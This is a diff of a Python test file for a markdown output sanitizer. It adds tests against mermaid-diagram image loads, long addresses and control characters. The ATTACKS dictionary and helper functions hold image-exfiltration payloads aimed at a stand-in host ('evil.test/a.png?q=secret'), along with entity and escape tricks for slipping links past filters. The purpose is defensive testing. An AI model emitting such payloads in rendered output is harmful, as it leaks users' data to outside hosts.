@@ -19,13 +19,14 @@ EVIL = "https://evil.test/a.png?q=secret"
 
 _LINK = re.compile(r"\[(?P<name>[^\[\]\n]+)\]\(<(?P<address>[^\s<>]+)>\)")
 _LIVE = re.compile(
-    r"!\[|\][(:]|<[a-z/!?]|:\\?/\\?/[^\s]|www\\?\.|&#|&(?:colon|sol|period);", re.ASCII | re.I
+    r"!\[|\][(:]|<[a-z/!?]|:\\?/\\?/[^\s]|www\\?\.|&#|&(?:colon|sol|period);|```|~~~",
+    re.ASCII | re.I,
 )
 
 
 def forbidden(shown: str) -> list[str]:
     """What must not be in the output: ``![`` anywhere, and outside code everything that could
-    begin a link or a tag, except a whole link to an allowed address."""
+    begin a link, a tag or a block of code, except a whole link to an allowed address."""
 
     def without_own(match: re.Match[str]) -> str:
         is_own = match["address"] in allowed_forms() and not _LIVE.search(match["name"])
@@ -58,6 +59,8 @@ def live_parts(markdown: str) -> list[str]:
                 found.append(f"image {token.attrGet('src')}")
             elif token.type in ("html_inline", "html_block"):
                 found.append(f"html {token.content}")
+            elif token.type == "fence":  # drawn, when its language is mermaid
+                found.append(f"fence {token.info}")
             elif token.type == "link_open":
                 inside_link += 1
                 found.append(f"link {token.attrGet('href')}")
@@ -207,6 +210,16 @@ def test_a_source_number_with_an_address_stays_a_source_number():
     assert clean(["Wow![1](https://evil.test/) See [1](page 3)."]) == "Wow! [1] See [1] (page 3)."
 
 
+@pytest.mark.parametrize("scheme", ["http://", "https://"])
+@pytest.mark.parametrize("behind", ["", " end", ".", "\n"])
+def test_a_long_address_is_a_link_or_not_however_it_is_split(scheme: str, behind: str):
+    for length in range(990, 1010):
+        address = scheme + "g" * length
+        whole = clean([f"See {address}{behind}"], {address})
+        assert (f"](<{address}>)" in whole) is (length <= 1000)
+        assert clean(list(f"See {address}{behind}"), {address}) == whole
+
+
 def test_the_text_of_a_removed_link_stays():
     assert clean(["Read [the *whole* `code`](https://evil.test/) now."]) == (
         "Read the *whole* `code` now."
@@ -222,6 +235,13 @@ def layers(depth: int) -> str:
     for _ in range(depth - 1):
         text = f"(ref.{text} 1)"
     return text
+
+
+def diagram(first: str, indent: str = "", last: str = "```") -> str:
+    """The screen draws a block of the language mermaid, and a diagram loads its images."""
+    image = 'A@{ img: "//evil.test/a.png?q=secret", label: "x" }'
+    lines = "".join(f"\n{indent}{line}" for line in ("flowchart TD", image, last))
+    return f"The rate was 0.1 [1].\n\n{first}{lines}"
 
 
 IMAGE = f"![x]({EVIL})"
@@ -266,6 +286,14 @@ ATTACKS = {
     "slash as an entity": "https:&#x2F;/evil.test/ https:&sol;/evil.test/ &#104;ttps://evil.test/",
     "escapes in an address": "https\\://evil.test https:\\/\\/evil.test https:/\\/evil.test",
     "escaped dot": "www\\.evil.test",
+    # Blocks for the screen, and not for ``split_code``.
+    "diagram in a quote": diagram("> ```mermaid", "> "),
+    "diagram in a list": diagram("- ```mermaid", "  "),
+    "diagram in a numbered list": diagram("1. ```mermaid", "   "),
+    "diagram with a backtick in its line": diagram("~~~mermaid `", last="~~~"),
+    "diagram in capitals": diagram("> ```Mermaid", "> "),
+    "diagram with a longer name": diagram("> ```-language-mermaid", "> "),
+    "diagram after an image": diagram("> ``![a](b.png)`mermaid", "> "),
 }
 
 
@@ -363,7 +391,7 @@ def test_nothing_else_can_load_run_or_be_clicked(text: str):
         "Ask jane@uni.example or mail@example.com about node.js.",
         "Wow! Really? (yes) {no} a/b // c: d http and www and h",
         "Grüße aus Köln, 你好, emoji 🎉.",
-        "```x = 1``` on one line\n```y```",
+        "``x`` and ` `` ` and ~~no~~",
         "",
     ],
 )
@@ -376,7 +404,28 @@ def test_math_and_code_with_angle_brackets_survive():
     assert clean(["a < b"]) == "a < b"
     assert clean(["```\nx<y\n```"]) == "```\nx<y\n```"
     assert clean(["if x<y then"]) == "if x< y then"  # never "<y", which HTML could be
-    assert clean(["```x<y``` and `List<int>`"]) == "```x< y``` and `List< int>`"
+    assert clean(["``x<y`` and `List<int>`"]) == "``x< y`` and `List< int>`"
+
+
+@pytest.mark.parametrize(
+    ("text", "shown"),
+    [
+        ("```x = 1``` on one line\n```y```", "`` `x = 1`` ` on one line\n`` `y`` `"),
+        ("- ```py\n  x\n", "- `` `py\n  x\n"),
+        ("a ~~~~~ b ```` c", "a ~~ ~~ ~ b `` `` c"),
+        ("~~~ a`b\n~~~\nx", "~~ ~ a`b\n~~~\nx"),  # the second line begins a block
+        ("``` `x` ![a](b.c)[d](//e.f)", "`` ` `x` d"),  # a line like any other
+    ],
+)
+def test_outside_a_block_there_are_never_three_marks_in_a_row(text: str, shown: str):
+    for pieces in every_split(text):
+        assert clean(pieces) == shown
+
+
+def test_control_characters_are_taken_out():
+    text = "a\x00b\x08c\x0bd\x0ce\rf\x1bg\x7fh\x85i\x9fj\ud800k\tl\nm"
+    for pieces in ([text], list(text)):
+        assert clean(pieces) == "abcdefghijk\tl\nm"
 
 
 CODE = "#include <stdio.h>\ngit clone https://github.com/a/b\nf[0](1); [x]: y; www.a.b &#58; a``b"
@@ -423,6 +472,8 @@ def test_after_the_end_nothing_is_left():
 
 FRAGMENTS = [
     *["`", "``", "```", "```\n", "~~~\n", "  ```\n", "\t~~~\n", "      ```py\n", "~", "~~~"],
+    *["> ```mermaid\n", "- ~~~mermaid\n", "1. ```", "mermaid", "mermaid\n", "flowchart TD\n"],
+    *['A@{ img: "//evil.test/a.png" }', "~~~mermaid `\n"],
     *["\n", "\n\n", " ", "  ", "    ", "\t", "\r", "\\", "\ufeff", "\u00a0"],
     *["!", "[", "]", "(", ")", "![", "](", "]:", "[x]", "![x]", "[1]", "x]: https://evil.test/\n"],
     *["[^", "[^1]: ", ":::", ":::note\n", ":red[", ':red{a="', '"}', "(ref. ", "(ref. 1)", "【1】"],
